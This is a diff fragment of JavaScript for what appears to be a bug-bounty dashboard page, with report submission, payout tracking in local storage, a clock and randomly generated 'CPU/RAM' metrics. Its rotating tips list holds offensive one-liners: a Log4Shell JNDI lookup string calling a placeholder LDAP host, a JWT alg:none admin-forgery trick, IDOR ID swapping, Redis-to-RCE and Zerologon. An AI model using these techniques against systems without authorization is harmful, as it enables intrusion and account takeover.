+async function writeReport(){const tgt=getId('rtgt')?.value.trim(),sev=getId('rsev')?.value,ttl=getId('rttl')?.value.trim(),desc=getId('rdesc')?.value.trim(),poc=getId('rpoc')?.value.trim();if(!ttl||!desc){alert('Fill title and description');return;}const o=getId('rptout');if(o){o.style.display='block';o.textContent='⏳ Writing report…';}try{const r=await fetch(`${B}/bugbounty/report`,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({target:tgt,severity:sev,title:ttl,description:desc,poc})});const d=await r.json();if(o)o.textContent=d.report;}catch{if(o)o.textContent='⚠ Backend offline';}}
+function loadPayoutsUI(){const tot=bbPayouts.filter(p=>p.st==='paid').reduce((s,p)=>s+Number(p.amt||0),0);const pend=bbPayouts.filter(p=>p.st==='pending').reduce((s,p)=>s+Number(p.amt||0),0);getId('pytot').textContent='$'+tot.toLocaleString();getId('pypend').textContent='$'+pend.toLocaleString();getId('pycnt').textContent=bbPayouts.length;const l=getId('pylist');if(!l)return;if(!bbPayouts.length){l.innerHTML='<div style="font-family:\'JetBrains Mono\';font-size:.6rem;color:var(--dim);padding:8px">No submissions yet.</div>';return;}const sc={Critical:'sc',High:'sh',Medium:'sm',Low:'sl2'};const ss={paid:'tg',pending:'to',triaged:'tc',submitted:'tw',duplicate:'tr'};l.innerHTML=bbPayouts.map((p,i)=>`<div style="display:flex;align-items:center;gap:5px;padding:6px 8px;border:1px solid var(--bd);border-radius:3px;background:rgba(0,0,0,.18)"><span class="sev ${sc[p.sev]||'sol'}">${p.sev}</span><span style="flex:1;font-size:.74rem">${p.ttl}</span><span style="font-family:'JetBrains Mono';font-size:.5rem;color:var(--dim)">${p.prog||''}</span><span class="tag ${ss[p.st]||'tw'}">${p.st}</span><span style="font-family:'Orbitron';font-size:.66rem;color:var(--g)">${p.amt?'$'+Number(p.amt).toLocaleString():''}</span><button style="background:none;border:none;color:var(--r);cursor:pointer;font-size:.7rem" onclick="delPayout(${i})">✕</button></div>`).join('');}
+function addPayout(){const ttl=getId('pyttl')?.value.trim();if(!ttl){alert('Enter title');return;}bbPayouts.push({prog:getId('pyprog')?.value.trim(),ttl,sev:getId('pysev')?.value,amt:getId('pyamt')?.value,st:getId('pyst')?.value,ts:new Date().toISOString()});localStorage.setItem('mbbp',JSON.stringify(bbPayouts));['pyprog','pyttl','pyamt'].forEach(id=>{const e=getId(id);if(e)e.value='';});loadPayoutsUI();}
+function delPayout(i){bbPayouts.splice(i,1);localStorage.setItem('mbbp',JSON.stringify(bbPayouts));loadPayoutsUI();}
+
+// ═══════════════════ TIPS + METRICS + CLOCK ════════════════
+const TIPS=['Always run recon before scanning. Passive intel (WHOIS, crt.sh, Shodan) gives you the full picture without alerting anyone.','For bug bounty: IDOR vulns pay well and are easy to find. Change numeric IDs in API calls to other users\' IDs.','JavaScript files hide gold — API keys, internal endpoints, admin panels. Download every .js and grep for "secret", "key", "token".','CVE-2021-44228 (Log4Shell): still unpatched in many systems. Check for JNDI in HTTP headers: ${jndi:ldap://x.x.x.x/a}','Redis on port 6379 with no auth = often full RCE via cron job or SSH key write. Check before anything else.','For privilege escalation: run LinPEAS immediately after getting a shell. It finds 90% of vectors in seconds.','Check .git/config on every web server you test. Exposed .git = full source code dump with credentias in history.','JWT alg:none bypass: decode the token, change alg to "none" and role to "admin", remove the signature. Many APIs accept it.','Zerologon (CVE-2020-1472) can compromise a whole Windows domain in 3 seconds with zero credentials. Always test on engagement.','Scan for port 6379 (Redis), 9200 (Elasticsearch), 27017 (MongoDB) — these are often open with no authentication in cloud environments.'];
+let tipI=0;function loadTip(){const e=getId('tip');if(e)e.textContent=TIPS[tipI%TIPS.length];tipI++;}setInterval(loadTip,25000);
+function startMetrics(){setInterval(()=>{const c=Math.round(22+Math.random()*18),r=Math.round(55+Math.random()*14);getId('mcpu').textContent=c+'%';getId('mram').textContent=r+'%';getId('mcpub').style.width=c+'%';getId('mramb').style.width=r+'%';},3800);}
+function startClock(){setInterval(()=>{const now=new Date();const t=now.toTimeString().slice(0,8);const e=getId('clk');if(e)e.textContent=t;},1000);}
+</script>
+</body>
+</html>
